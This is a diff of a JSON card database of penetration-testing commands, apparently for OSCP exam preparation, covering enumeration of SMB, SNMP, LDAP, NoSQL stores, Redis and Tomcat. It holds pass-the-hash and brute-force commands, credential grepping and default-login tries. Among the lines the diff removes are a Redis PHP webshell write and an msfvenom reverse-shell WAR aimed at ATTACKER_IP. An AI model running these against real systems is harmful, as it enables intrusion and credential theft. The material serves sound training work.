@@ -1155,7 +1155,7 @@
     "explanation": "Credentialed run with the AD domain stated explicitly"
    },
    {
-    "cmd": "nxc_plus -t $IP -u user -H 'aad3b435:NTHASH'",
+    "cmd": "nxc_plus -t $IP -u user -H '<NTHASH>'",
     "explanation": "Pass-the-hash: test an NT hash across the protocols instead of a password",
     "note": "Needs a hash you already own; the aad3b435 placeholder is the LM half and the NT half is what matters."
    },
@@ -1264,11 +1264,6 @@
    {
     "cmd": "searchsploit -x '<EDB_ID>'",
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
-   },
-   {
-    "cmd": "nmap -Pn --reason -sV --version-all -p <PORT> $IP",
-    "explanation": "Aggressive version detection, worth the extra time on a port nothing else has identified",
-    "note": "Slower, and it tries every probe. Run it on the one stubborn port, not across the whole host."
    }
   ],
   "conditional": {
@@ -1478,7 +1473,7 @@
     "explanation": "Use a private key you have found. The key file must not be readable by anyone else or the client refuses it"
    },
    {
-    "cmd": "hydra -l <user> -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4",
+    "cmd": "hydra -l '<USER>' -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4",
     "explanation": "Password brute force over SSH, only ever with a username you already know",
     "note": "Slow and loud. Keep the thread count low, and do not start it as an enumeration step - only with a real username and a reason."
    },
@@ -1704,10 +1699,6 @@
     "explanation": "Zone transfer through dnsrecon: it tries every nameserver it finds rather than the one you guessed"
    },
    {
-    "cmd": "for h in $(cat /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt); do host $h.'<DOMAIN>'; done | grep -v 'not found'",
-    "explanation": "Subdomain brute force with nothing but host, when dnsrecon is refused or you want to control the list"
-   },
-   {
     "cmd": "dnsrecon -d '<DOMAIN>' -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt",
     "explanation": "The same brute force done properly - faster, and it reports the record type as well as the name"
    },
@@ -1801,10 +1792,6 @@
    {
     "cmd": "searchsploit -x '<EDB_ID>'",
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
-   },
-   {
-    "cmd": "nmap -sU -p 69 --script tftp-enum --script-args tftp-enum.filelist=/usr/share/nmap/nselib/data/tftplist.txt $IP",
-    "explanation": "Guess filenames when you cannot list. Device configs are the usual prize"
    }
   ],
   "links": [],
@@ -1903,10 +1890,6 @@
    {
     "cmd": "rsh $IP -l root id",
     "explanation": "Non-interactive form — runs one command, which is the quickest confirmation that the trust exists"
-   },
-   {
-    "cmd": "for u in root admin test user guest; do finger \"$u@$IP\"; done",
-    "explanation": "Sweeps a short list of likely accounts when the bare finger @ query returns nothing"
    }
   ],
   "links": [],
@@ -1942,7 +1925,7 @@
     "explanation": "Fingerprint first: server, framework, CMS and page title in one line, so you know what you are attacking"
    },
    {
-    "cmd": "mkdir -p scans && gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -o scans/gobuster.txt -t 50",
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -t 50",
     "explanation": "Directory brute force with a medium wordlist. Start here, widen only if it comes back empty"
    },
    {
@@ -1950,8 +1933,8 @@
     "explanation": "Five known info-leak paths in two seconds - robots.txt, sitemap, an exposed .git, .env and a backed-up wp-config"
    },
    {
-    "cmd": "mkdir -p scans && nikto -h <PROTO>://$IP:<PORT> -maxtime 300 -nointeractive -o scans/nikto-<PORT>.txt",
-    "explanation": "The standard scan: server, headers, known paths and obvious misconfigurations. Time-boxed, never prompts, and written to a file you can paste into the report"
+    "cmd": "nikto -h <PROTO>://$IP:<PORT> -maxtime 300 -nointeractive",
+    "explanation": "The standard scan: server, headers, known paths and obvious misconfigurations. Time-boxed and never prompts"
    }
   ],
   "links": [
@@ -2034,10 +2017,6 @@
     "explanation": "NSE walks a list of known paths and apps before you start a directory brute - cheap, and allowed where a scanner is not"
    },
    {
-    "cmd": "gobuster dir -u http://$IP:<PORT> -w /usr/share/wordlists/dirb/big.txt -p pattern.txt",
-    "explanation": "Pattern mode for versioned APIs: a pattern file of {GOBUSTER}/v1 and /v2 finds endpoints a flat list never will"
-   },
-   {
     "cmd": "nikto -h https://$IP:<PORT> -ssl -maxtime 300 -nointeractive",
     "explanation": "WHEN the standard scan reports a protocol error or an empty page: this forces TLS. Nikto guesses from the port number and gets 8443 wrong often enough to matter"
    },
@@ -2046,11 +2025,11 @@
     "explanation": "WHEN vhost fuzzing found a name: the default site and a virtual host are different applications, and a vhost with no DNS record is reachable no other way"
    },
    {
-    "cmd": "mkdir -p scans && gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x php,html,txt,bak,old,asp,aspx,jsp -o scans/gobuster-files.txt -t 50",
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x php,html,txt,bak,old,asp,aspx,jsp -t 50",
     "explanation": "File brute force with extensions - the pass that catches hidden scripts and .bak copies"
    },
    {
-    "cmd": "mkdir -p scans && feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -o scans/ferox.txt",
+    "cmd": "feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt",
     "explanation": "Recursive brute force, which follows directories it finds instead of stopping at the first level",
     "note": "Recursion multiplies requests. Watch it does not run away on a site that answers 200 to everything."
    },
@@ -2089,8 +2068,8 @@
   "description": "WordPress is the most common CMS on OSCP. Go deeper than basic wpscan: REST API, xmlrpc brute force, debug logs, aggressive plugin detection.",
   "commands": [
    {
-    "cmd": "wpscan --url http://$IP --enumerate ap,at,u,cb,dbe --plugins-detection aggressive --api-token '<TOKEN>'",
-    "explanation": "The full enumeration pass - plugins, themes, users and configuration backups, with aggressive plugin detection",
+    "cmd": "wpscan --url http://$IP --enumerate ap,at,u,cb,dbe --plugins-detection aggressive",
+    "explanation": "The full enumeration pass - plugins, themes, users and configuration backups, with aggressive plugin detection. Add --api-token only if you have one and Kali has internet; it adds vulnerability data, not detection",
     "note": "The API token is a placeholder: substitute a real one, or expect the command to error. Without a token you still get enumeration, just less vulnerability detail."
    },
    {
@@ -2586,10 +2565,6 @@
    {
     "cmd": "rpcclient -U '' -N $IP",
     "explanation": "Interactive null session - useful for trying enumdomgroups, querydispinfo and lsaquery once a null bind works"
-   },
-   {
-    "cmd": "rpcinfo $IP",
-    "explanation": "List the RPC services registered on a Linux host. An NFS entry here sends you to the NFS card"
    }
   ],
   "ports": [
@@ -2717,10 +2692,6 @@
     "explanation": "Which dialects and whether signing is required - signing off is what makes a relay possible later"
    },
    {
-    "cmd": "sudo nbtscan -r $SUBNET",
-    "explanation": "NetBIOS sweep across the subnet - names and logged-on users, and it finds hosts that ignore ping"
-   },
-   {
     "cmd": "smbclient //$IP/ShareName -N",
     "explanation": "Open one named share with a null session and browse it by hand",
     "note": "ShareName is a placeholder - substitute a share from your listing."
@@ -2733,11 +2704,6 @@
     "cmd": "smbclient //$IP/ShareName -N -c 'recurse;prompt;mget *'",
     "explanation": "Download a whole share recursively in one command",
     "note": "ShareName is a placeholder. Download into an empty directory and treat the files as untrusted."
-   },
-   {
-    "cmd": "mkdir -p scans && smbmap -H $IP -u '' -p '' -r 2>/dev/null | tee scans/smbmap.txt; smbclient -N -L //$IP 2>/dev/null | grep -i 'disk' | awk '{print $1}' | while read share; do echo \"=== $share ===\"; smbclient -N //$IP/$share -c 'recurse ON; prompt OFF; mget *' 2>/dev/null; done",
-    "explanation": "Enumerate, then recursively pull every accessible share in one pipeline",
-    "note": "Errors are redirected away in this pipeline, so a silent run can mean access denied rather than an empty share. Check the saved smbmap output."
    },
    {
     "cmd": "nxc smb $IP --shares",
@@ -2788,8 +2754,12 @@
   "description": "SNMP with default community strings leaks enormous info: running processes, installed software, network config, sometimes credentials. Often overlooked — check your UDP scan.",
   "commands": [
    {
+    "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $IP",
+    "explanation": "Brute the community string. Run this before concluding SNMP is absent, because a wrong string looks exactly like a closed port"
+   },
+   {
     "cmd": "snmpwalk -v2c -c public $IP",
-    "explanation": "Walk the whole tree with the default community string. Save or page the output, it is long"
+    "explanation": "Walk the whole tree with the community onesixtyone found (public is the default). Page it, it is long"
    },
    {
     "cmd": "snmp-check $IP -c public",
@@ -2866,20 +2836,12 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "snmp-check $IP -c '<COMMUNITY>'",
-    "explanation": "A formatted report - users, processes, software, network - instead of a raw OID walk"
+    "cmd": "snmpbulkwalk -v2c -c public $IP . | grep -iE 'pass|user|login'",
+    "explanation": "Bulk walk the whole tree and grep it for credential-shaped strings. Far faster than snmpwalk on a large tree"
    },
    {
-    "cmd": "snmpbulkwalk -v2c -c '<COMMUNITY>' $IP . > snmp.txt && grep -iE 'pass|user|login' snmp.txt",
-    "explanation": "Bulk walk the whole tree, then grep it offline. Far faster than snmpwalk on a large tree"
-   },
-   {
-    "cmd": "snmpwalk -c <COMMUNITY> -v1 $IP 1.3.6.1.2.1.6.13.1.3",
+    "cmd": "snmpwalk -c public -v1 $IP 1.3.6.1.2.1.6.13.1.3",
     "explanation": "The TCP connection table: services listening on loopback that your port scan can never see"
-   },
-   {
-    "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $IP",
-    "explanation": "Brute the community string. Run this before concluding SNMP is absent, because a wrong string looks exactly like a closed port"
    },
    {
     "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.2",
@@ -2894,6 +2856,10 @@
     "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.4.1.77.1.2.25",
     "explanation": "Just the Windows user list, where that branch is populated",
     "note": "Windows-specific branch. Empty on Linux hosts by design."
+   },
+   {
+    "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.4.1.8072.1.3.2",
+    "explanation": "NET-SNMP extend table: scripts the admin wired into SNMP, with their command lines and output. A classic place for a password or a command you can influence"
    }
   ],
   "conditional": {
@@ -2927,7 +2893,7 @@
     "explanation": "Get the real base DN. Always the first LDAP command, because every later query depends on it"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$IP -b 'DC=domain,DC=local' '(objectClass=person)' sAMAccountName description memberOf",
+    "cmd": "ldapsearch -x -H ldap://$IP -b '<BASE_DN>' '(objectClass=person)' sAMAccountName description memberOf",
     "explanation": "Dump users with their descriptions and group memberships over an anonymous bind. Substitute the DN you just retrieved"
    }
   ],
@@ -3003,7 +2969,7 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$IP -b 'DC=domain,DC=local' '(objectClass=*)' | grep -iE 'pass|pwd|secret'",
+    "cmd": "ldapsearch -x -H ldap://$IP -b '<BASE_DN>' '(objectClass=*)' | grep -iE 'pass|pwd|secret'",
     "explanation": "Pull everything and grep the attributes for password-shaped strings",
     "note": "Potentially a very large transfer. Watch for a server size limit silently truncating it."
    },
@@ -3012,7 +2978,7 @@
     "explanation": "NSE equivalents - the root DSE and a generic search, useful as a quick confirmation"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=computer)' name operatingSystem",
+    "cmd": "ldapsearch -x -H ldap://$IP -D 'user@domain.local' -w 'password' -b '<BASE_DN>' '(objectClass=computer)' name operatingSystem",
     "explanation": "With a credential: enumerate computers and their operating system versions",
     "note": "Needs a working credential."
    },
@@ -3227,7 +3193,7 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "impacket-mssqlclient sa:'<SA_PASSWORD>'@$IP",
+    "cmd": "impacket-mssqlclient sa:'<PASS>'@$IP",
     "explanation": "Interactive MSSQL client with the sa password. sa is a SQL login, so do not force integrated Windows authentication - that switches to NTLM and fails. A domain SQL login is the variant shown in the second half of the line"
    },
    {
@@ -3358,7 +3324,7 @@
     "explanation": "List the exports and, just as important, which hosts each one is exported to"
    },
    {
-    "cmd": "mkdir /tmp/nfs && sudo mount -t nfs $IP:/sharename /tmp/nfs",
+    "cmd": "mkdir -p /tmp/nfs && sudo mount -t nfs $IP:'<EXPORT>' /tmp/nfs",
     "explanation": "Mount a listed export locally and read it. The path must match showmount exactly"
    }
   ],
@@ -3422,7 +3388,7 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "sudo mount -o nolock -t nfs $IP:/share /tmp/nfs",
+    "cmd": "sudo mount -o nolock -t nfs $IP:'<EXPORT>' /tmp/nfs",
     "explanation": "Mount without locking, which some older NFS servers need",
     "note": "Try this when the plain mount hangs or is refused rather than concluding the export is inaccessible."
    },
@@ -3457,6 +3423,109 @@
   ]
  },
  {
+  "id": "v6-svc-nosql",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "Elasticsearch / MongoDB / CouchDB / Docker API enumeration (9200, 27017, 5984, 2375)",
+  "ports": [
+   "2375",
+   "5984",
+   "9200",
+   "27017"
+  ],
+  "objective": "Find out whether these data stores are exposed without authentication, and read what they hold.",
+  "description": "Elasticsearch, MongoDB and CouchDB all default to no authentication, and all three are frequently bound to every interface by mistake. Exposed, they are a full read of the application data — which is usually where the credentials are.",
+  "prereqs": [
+   {
+    "text": "Any of ports 9200, 27017 or 5984 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "curl -s \"http://$IP:9200/\"",
+    "explanation": "Elasticsearch returns a JSON banner with the cluster name and exact version when it is open"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:9200/_cat/indices?v\"",
+    "explanation": "Lists every index with its document count — the fastest way to see what data is held"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script mongodb-info,couchdb-databases -p 27017,5984 $IP",
+    "explanation": "Fingerprints MongoDB and lists CouchDB databases without needing a client, neither of which is installed here"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:5984/_all_dbs\"",
+    "explanation": "CouchDB returns a JSON array of every database name when authentication is off"
+   }
+  ],
+  "expected": "An open Elasticsearch returns a JSON object containing name, cluster_name and a version block; a protected one returns 401 with a security_exception. mongodb-info prints the server version and build info, or an authentication error. CouchDB returns a JSON array such as [\"_users\",\"_replicator\"], or {\"error\":\"unauthorized\"}.",
+  "interpretation": "Version matters most for Elasticsearch, where older releases have unauthenticated code execution worth searchsploiting the moment you have the number. For all three, the real prize is the data rather than the service: search the indexes and collections for password, token, secret and user, because an application data store is where reused credentials live and those credentials are what move you onto the host or into the domain. CouchDB additionally exposes an admin API, so check whether you can create a user — on an unauthenticated instance that is often a route to the Futon interface and from there to configuration. Treat any of these answering from the network as a finding to record even if the data looks dull, because it is almost never intended.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A store answered without authentication — record the version and what the data holds. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "All three require authentication you do not have. COMPLETE.",
+    "next": "v3-sa-14c"
+   },
+   {
+    "set": "working",
+    "when": "Reading through indexes or collections. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "review",
+    "when": "A store answers but the data has not been reviewed. Come back after a foothold, a credential or a tunnel."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "searchsploit '<PRODUCT>' '<VERSION>'",
+    "explanation": "The version you just read is a finding in its own right. Search it before working the service by hand, and read the result with searchsploit -x before you run anything"
+   },
+   {
+    "cmd": "searchsploit -x '<EDB_ID>'",
+    "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
+   },
+   {
+    "cmd": "curl -s http://$IP:2375/containers/json",
+    "explanation": "An unauthenticated Docker API is root on the host: run a container mounting / and chroot into it"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:9200/_search?pretty&size=100\"",
+    "explanation": "Dumps the first hundred documents across every index for a quick look at what is stored"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:5984/_all_dbs\" -u admin:admin",
+    "explanation": "CouchDB with the default credential pair, worth one try when the anonymous call returns unauthorized"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-web-5",
+    "title": "SQL injection — NoSQL injection (MongoDB)",
+    "why": "the same engine reached through a web application instead"
+   },
+   {
+    "id": "v6-exp-nosql",
+    "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
+    "why": "what to do with this service once you know what it is"
+   },
+   {
+    "id": "v3-sa-25",
+    "title": "Searchsploit for known CVEs",
+    "why": "the deeper pass once you have the exact product and version"
+   }
+  ],
+  "install": "No mongosh or mongo client is installed on this Kali — the nmap mongodb-info script covers fingerprinting, and deeper work needs a client installed first.",
+  "priority": 25
+ },
+ {
   "id": "v6-svc-proxy",
   "phase": "Standalone: Service Enumeration",
   "env": "kali",
@@ -3487,7 +3556,7 @@
     "explanation": "The same trick against a second internal port; iterate the ports your scan could not see"
    },
    {
-    "cmd": "curl -s -I -x \"http://$IP:3128\" \"http://$SUBNET.1/\"",
+    "cmd": "curl -s -I -x \"http://$IP:3128\" \"http://<NEXT_IP>/\"",
     "explanation": "Reaches a neighbouring host through the proxy, which tests whether it gets you across the segment"
    }
   ],
@@ -3564,8 +3633,8 @@
     "explanation": "MySQL version, readable user list, blank-password check and the authentication-bypass issue"
    },
    {
-    "cmd": "mysql -h $IP -u root -p'' --connect-timeout 5 -e 'SELECT version();'",
-    "explanation": "The blank-root test, by hand. A refusal names the host it saw you come from, which is itself useful"
+    "cmd": "mysql -h $IP -u root --skip-ssl --connect-timeout 5 -e 'SELECT version();'",
+    "explanation": "The blank-root test, by hand: no -p means no password is sent. --skip-ssl because the installed MariaDB 11 client insists on TLS that older servers do not offer. A refusal names the host it saw you come from"
    },
    {
     "cmd": "nmap -Pn --script mysql-info,mysql-users,mysql-dump-hashes -p 3306 $IP",
@@ -3637,12 +3706,8 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "mysql -h $IP -u root --skip-ssl -e 'SELECT 1;'",
-    "explanation": "Older servers reject the client default TLS. --skip-ssl is the fix for a handshake error that looks like a refused login"
-   },
-   {
-    "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' --ssl-mode=DISABLED -e 'SELECT 1;'",
-    "explanation": "Older servers refuse the client default TLS; this is the fix for an unexplained handshake error"
+    "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' --skip-ssl -e 'SELECT 1;'",
+    "explanation": "With a found credential. --ssl-mode is the Oracle MySQL client flag; the MariaDB client here takes --skip-ssl"
    }
   ]
  },
@@ -3957,112 +4022,6 @@
   ]
  },
  {
-  "id": "v6-svc-nosql",
-  "phase": "Standalone: Service Enumeration",
-  "env": "kali",
-  "kind": "check",
-  "title": "Elasticsearch / MongoDB / CouchDB enumeration (9200, 27017, 5984)",
-  "ports": [
-   "5984",
-   "9200",
-   "27017"
-  ],
-  "objective": "Find out whether these data stores are exposed without authentication, and read what they hold.",
-  "description": "Elasticsearch, MongoDB and CouchDB all default to no authentication, and all three are frequently bound to every interface by mistake. Exposed, they are a full read of the application data — which is usually where the credentials are.",
-  "prereqs": [
-   {
-    "text": "Any of ports 9200, 27017 or 5984 open on this host",
-    "need": "scan"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "curl -s \"http://$IP:9200/\"",
-    "explanation": "Elasticsearch returns a JSON banner with the cluster name and exact version when it is open"
-   },
-   {
-    "cmd": "curl -s \"http://$IP:9200/_cat/indices?v\"",
-    "explanation": "Lists every index with its document count — the fastest way to see what data is held"
-   },
-   {
-    "cmd": "nmap -Pn --reason --script mongodb-info,couchdb-databases -p 27017,5984 $IP",
-    "explanation": "Fingerprints MongoDB and lists CouchDB databases without needing a client, neither of which is installed here"
-   },
-   {
-    "cmd": "curl -s \"http://$IP:5984/_all_dbs\"",
-    "explanation": "CouchDB returns a JSON array of every database name when authentication is off"
-   }
-  ],
-  "expected": "An open Elasticsearch returns a JSON object containing name, cluster_name and a version block; a protected one returns 401 with a security_exception. mongodb-info prints the server version and build info, or an authentication error. CouchDB returns a JSON array such as [\"_users\",\"_replicator\"], or {\"error\":\"unauthorized\"}.",
-  "interpretation": "Version matters most for Elasticsearch, where older releases have unauthenticated code execution worth searchsploiting the moment you have the number. For all three, the real prize is the data rather than the service: search the indexes and collections for password, token, secret and user, because an application data store is where reused credentials live and those credentials are what move you onto the host or into the domain. CouchDB additionally exposes an admin API, so check whether you can create a user — on an unauthenticated instance that is often a route to the Futon interface and from there to configuration. Treat any of these answering from the network as a finding to record even if the data looks dull, because it is almost never intended.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A store answered without authentication — record the version and what the data holds. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "All three require authentication you do not have. COMPLETE.",
-    "next": "v3-sa-14c"
-   },
-   {
-    "set": "working",
-    "when": "Reading through indexes or collections. Stay on this until it resolves one way or the other."
-   },
-   {
-    "set": "review",
-    "when": "A store answers but the data has not been reviewed. Come back after a foothold, a credential or a tunnel."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "searchsploit '<PRODUCT>' '<VERSION>'",
-    "explanation": "The version you just read is a finding in its own right. Search it before working the service by hand, and read the result with searchsploit -x before you run anything"
-   },
-   {
-    "cmd": "searchsploit -x '<EDB_ID>'",
-    "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
-   },
-   {
-    "cmd": "curl -s http://$IP:2375/containers/json",
-    "explanation": "An unauthenticated Docker API is root on the host: run a container mounting / and chroot into it"
-   },
-   {
-    "cmd": "echo 'stats items' | nc -nv $IP 11211",
-    "explanation": "Memcached key statistics, then memcdump to read the cached objects - session tokens live here"
-   },
-   {
-    "cmd": "curl -s \"http://$IP:9200/_search?pretty&size=100\"",
-    "explanation": "Dumps the first hundred documents across every index for a quick look at what is stored"
-   },
-   {
-    "cmd": "curl -s \"http://$IP:5984/_all_dbs\" -u admin:admin",
-    "explanation": "CouchDB with the default credential pair, worth one try when the anonymous call returns unauthorized"
-   }
-  ],
-  "links": [],
-  "tools": [],
-  "seeAlso": [
-   {
-    "id": "v3-web-5",
-    "title": "SQL injection — NoSQL injection (MongoDB)",
-    "why": "the same engine reached through a web application instead"
-   },
-   {
-    "id": "v6-exp-nosql",
-    "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
-    "why": "what to do with this service once you know what it is"
-   },
-   {
-    "id": "v3-sa-25",
-    "title": "Searchsploit for known CVEs",
-    "why": "the deeper pass once you have the exact product and version"
-   }
-  ],
-  "install": "No mongosh or mongo client is installed on this Kali — the nmap mongodb-info script covers fingerprinting, and deeper work needs a client installed first.",
-  "priority": 25
- },
- {
   "id": "v3-sa-14c",
   "phase": "Standalone: Service Enumeration",
   "title": "WinRM enumeration (5985, 5986)",
@@ -4140,7 +4099,7 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "evil-winrm -i $IP -u 'user' -H '<NTLM_HASH>'",
+    "cmd": "evil-winrm -i $IP -u 'user' -H '<NTHASH>'",
     "explanation": "The same shell using an NT hash instead of a password"
    },
    {
@@ -4198,7 +4157,7 @@
     "explanation": "Converts the X dump into a PNG you can actually open and attach as evidence"
    },
    {
-    "cmd": "xdotool search --name . getwindowname %@ 2>/dev/null",
+    "cmd": "DISPLAY=$IP:0 xdotool search --name . getwindowname %@ 2>/dev/null",
     "explanation": "Lists the window titles on the target display, which names the applications in use without needing a screenshot"
    }
   ],
@@ -4233,7 +4192,7 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "xdotool key --window \"$WID\" --clearmodifiers --delay 100 ctrl+alt+t",
+    "cmd": "DISPLAY=$IP:0 xdotool key --clearmodifiers ctrl+alt+t",
     "explanation": "Interacts with the session directly once access is granted — opens a terminal on the victim desktop. Noisy, so use it late"
    }
   ],
@@ -4257,20 +4216,20 @@
  {
   "id": "v3-sa-14",
   "phase": "Standalone: Service Enumeration",
-  "title": "Redis / Memcached / unusual services",
-  "description": "Uncommon services are often the intended attack vector. Redis without auth = file write = webshell or SSH key. Always research any unfamiliar port.",
+  "title": "Redis / Memcached (6379, 11211)",
+  "description": "Redis and Memcached both ship with no authentication. Redis without a password is a file write, so a webshell or an SSH key; the exploitation card has the writes.",
   "commands": [
    {
-    "cmd": "nc $IP '<PORT>'",
-    "explanation": "Connect raw to the unknown port. Send a newline, an HTTP request, anything - an error message is a fingerprint"
-   },
-   {
-    "cmd": "searchsploit '<service-name>'",
-    "explanation": "Search the local exploit database for the product and version you identified"
-   },
-   {
     "cmd": "redis-cli -h $IP info",
-    "explanation": "Redis: if info returns a version block, there is no authentication and you have full access"
+    "explanation": "Redis: a version block back means there is no authentication and you have full access. NOAUTH means it wants a password"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script redis-info,memcached-info -p 6379,11211 $IP",
+    "explanation": "Version and configuration for either service without a client"
+   },
+   {
+    "cmd": "echo 'stats items' | nc -nv $IP 11211",
+    "explanation": "Memcached: slab statistics, which name the cached keys you can then fetch with get. Session tokens live here"
    }
   ],
   "links": [
@@ -4324,21 +4283,20 @@
   ],
   "alternatives": [
    {
-    "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename shell.php && redis-cli -h $IP set test '<?php system($_GET[\"cmd\"]); ?>' && redis-cli -h $IP save",
-    "explanation": "Redis: repoint persistence at a web root and save a PHP file through it",
-    "note": "This writes to the target and changes server configuration. It needs the real web root and a Redis process that can write there; the wrong path just errors."
+    "cmd": "searchsploit '<PRODUCT>' '<VERSION>'",
+    "explanation": "The version you just read is a finding in its own right. Search it before working the service by hand, and read the result with searchsploit -x before you run anything"
    },
    {
-    "cmd": "redis-cli -h $IP config set dir /root/.ssh && redis-cli -h $IP config set dbfilename authorized_keys",
-    "explanation": "Redis: repoint persistence at an SSH directory in preparation for writing key material",
-    "note": "As written this only sets the output directory and filename - you still need to store the public key as a value and trigger a save for anything to be written. Also changes server configuration."
+    "cmd": "searchsploit -x '<EDB_ID>'",
+    "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    }
   ],
   "conditional": {
    "when": "the scan shows a port nmap could not confidently fingerprint, or a service you do not recognise such as Redis or Memcached"
   },
   "ports": [
-   "6379"
+   "6379",
+   "11211"
   ],
   "priority": 24,
   "seeAlso": [
@@ -4436,24 +4394,19 @@
   "id": "v3-sa-14g",
   "phase": "Standalone: Service Enumeration",
   "title": "Tomcat manager (8080, 8443)",
-  "description": "Apache Tomcat with accessible manager app = instant shell via WAR file deploy. Default creds are extremely common.",
+  "description": "Apache Tomcat with a reachable manager and a default or reused login is a shell through a WAR deploy. This card finds the manager and the login; the exploitation card deploys.",
   "commands": [
    {
-    "cmd": "curl -u 'tomcat:s3cret' http://$IP:8080/manager/html",
-    "explanation": "Try the well-known default manager credentials. Read the status code: 401 is a wrong password, 403 is a source-address restriction"
+    "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' http://$IP:8080/manager/html",
+    "explanation": "Is the manager there? 401 means it is and wants a login, 403 means it is restricted by source address, 404 means it is not deployed"
    },
    {
-    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o shell.war",
-    "explanation": "Build the WAR payload. Point it at your listener address and port",
-    "note": "Payload generation, which is not the same as using framework exploit modules - but confirm the current exam restrictions yourself rather than relying on this note."
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt http-get://$IP:8080/manager/html -t 4",
+    "explanation": "Work through the Tomcat default pairs (tomcat:s3cret, admin:admin and the rest). A hit goes straight to the exploitation card"
    },
    {
-    "cmd": "curl -u 'tomcat:s3cret' --upload-file shell.war 'http://$IP:8080/manager/text/deploy?path=/shell'",
-    "explanation": "Upload and deploy the WAR through the manager's scripted endpoint"
-   },
-   {
-    "cmd": "curl http://$IP:8080/shell/",
-    "explanation": "Request the deployed context path to trigger it. Listener running first"
+    "cmd": "curl -s -u 'tomcat:s3cret' http://$IP:8080/manager/text/list",
+    "explanation": "One known default by hand. A list of applications back means the login works and has manager-script rights"
    }
   ],
   "links": [
@@ -4516,15 +4469,6 @@
    {
     "cmd": "searchsploit -x '<EDB_ID>'",
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
-   },
-   {
-    "cmd": "nmap -Pn --reason --script http-tomcat-manager-default-creds -p 8080 $IP",
-    "explanation": "NSE check that tries a set of default Tomcat credential pairs for you"
-   },
-   {
-    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt http-get://$IP:8080/manager/html -t 10",
-    "explanation": "Work through a Tomcat-specific default credential list",
-    "note": "A credential attack against a web login. Keep the thread count modest and stop as soon as one pair works."
    }
   ],
   "conditional": {
@@ -5545,6 +5489,85 @@
   ]
  },
  {
+  "id": "v6-exp-nosql",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
